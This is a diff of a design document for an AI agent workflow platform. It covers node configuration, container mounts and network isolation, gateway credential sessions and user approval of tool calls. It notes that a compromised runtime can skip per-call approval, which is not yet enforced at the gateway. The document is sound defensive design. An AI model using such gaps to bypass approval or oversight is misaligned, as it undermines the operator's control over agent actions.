+| Node | `config` | Specify the model and tool grants, including `allowed_tools` (§1.5). |
+| Node | `can_interact` | Identify the node that handles conversations. |
+| Node | `sources` | Name the node's document folders and specify which ones to index for search (§7.5). |
+| Node | `schedules` | Start a chain independently of conversations (§1.9). |
+| Node | `uses_files_from` | Grant read-only access to other tasks' published files. |
+| Node | `listens_to` | Subscribe to task events independently of file access. |
 
-`scout` has no edges, so its chain is itself. Every six hours it runs once, however
-many chats are open. When its report changed, `expert` is woken in every chat that
-has written to the bot, and sends what changed to `operator` to pass on. In
-between, `expert` reads the same report in whichever chat asks.
-
-Users author nodes, prompts, tool grants, edges and workflow settings. They do not write
-Dockerfiles. Tasks run on the curated runtime image. A task with a Code bundle
-gets it read-only at `/code`. Original documents stay on the host and the task
-searches its indexes through `DocumentSearch`.
-
-A node lists the source folders it needs by name, and marks the ones it searches (§1.5):
-
-```yaml
-  - name: analyst
-    sources:                      # folders under docs/analyst/, by name
-      - name: handbook
-        index:                    # searched with DocumentSearch
-          embedding: openai/text-embedding-3-small    # leave out for keyword search
-```
-
-The files are not in the document. A workflow whose listed sources are not in the project
-does not start (§1.8).
+Tasks run on the curated runtime image. The supervisor mounts a task's Code bundle
+read-only at `/code`. Source documents stay on the host under
+`docs/<node>/<source>/`. The gateway serves indexed passages through
+`DocumentSearch`. Root checks that the listed sources and required indexes
+exist before starting the workflow (§1.8).
 
 ### 7.2 Supervisor — starting a node run
 
@@ -1412,7 +1276,7 @@ argv = [
     "--user", f"{uid}:{gid}",                   # the invoking user: not root
     "-v", f"{workspace}:/workspace",            # … except this node's own folder
     "-v", f"{code}:/code:ro",                   # for a configured Code bundle
-    "-v", f"{published}:/published/{task}:ro",  # one per task in its listens_to
+    "-v", f"{published}:/published/{task}:ro",  # one per task in uses_files_from
     "-v", f"{publishing}:/publish",             # only for a task that publishes
     "--network", network,                       # this node's own, --internal
     "-e", "HTTPS_PROXY", "-e", "HTTP_PROXY",    # by name: values never on a command line
@@ -1504,10 +1368,11 @@ Root builds an index, and asks the gateway for the embeddings through a session 
 That session is registered with the embedding model and no tools. A node's session is
 registered with no model, so a sandbox cannot spend the key on embeddings of its choosing.
 
-**Approval belongs here too.** A credentialed tool that needs the user's approval should be
-gated at the gateway, which can ask the user through root, rather than in the runtime,
-which a subverted sandbox can skip. Today the runtime asks, under `ask` permissions,
-through its supervisor. Gateway-side approval is *not built*.
+**Per-call approval is a runtime check.** In `ask` mode the runtime requests
+approval through its supervisor for calls that require it (§5.2). Approved
+MCP tools run under the operator's existing approval (§1.2). A compromised
+runtime can skip a per-call check. The gateway enforces tool grants
+independently. Per-call approval at the gateway is *not built* (§9.1).
 
 ### 7.6 Egress proxy — configuration only
 
@@ -1745,7 +1610,7 @@ refactor. It widens a secret's blast radius by one process.
 
 | Piece | Where | Why it matters |
 |---|---|---|
-| Reversible workspace | §1.1 | turns a destructive write into an annoyance |
+| Reversible workspace | §1.1 | lets the operator inspect and roll back a turn's changes |
 | Approval at the gateway | §7.5 | a subverted runtime can skip asking |
 | Per-node credential grants and minting | §4.2, §4.5 | needed before any SaaS tool |
 | Constrained edges, and approval on first use | §1.6 | narrows the confused-deputy channel |
@@ -1755,7 +1620,7 @@ refactor. It widens a secret's blast radius by one process.
 | Docker socket proxy | §3.4 | narrows the most privileged access in the design |
 | TLS listener with a configured token | §3.3, §5.1 | remote access with neither an SSH tunnel nor a front end |
 | Configurable isolation runtime | §1.4, §5.1 | gVisor for users who want a kernel boundary |
-| Approvals delivered into the chat | §5.2 | a channel-driven workflow can ask its user |
+| Approvals delivered over chat | §5.2 | lets the operator review requests remotely while keeping approval authority separate from visitor access |
 | Listing served projects | §1.8 | one command shows every project running on the machine |
 | Installers and multi-arch images | §6.1, §6.2 | other people can install it without Docker Desktop |
 | Version handshake | §6.4 | a mismatch refuses clearly instead of failing subtly |
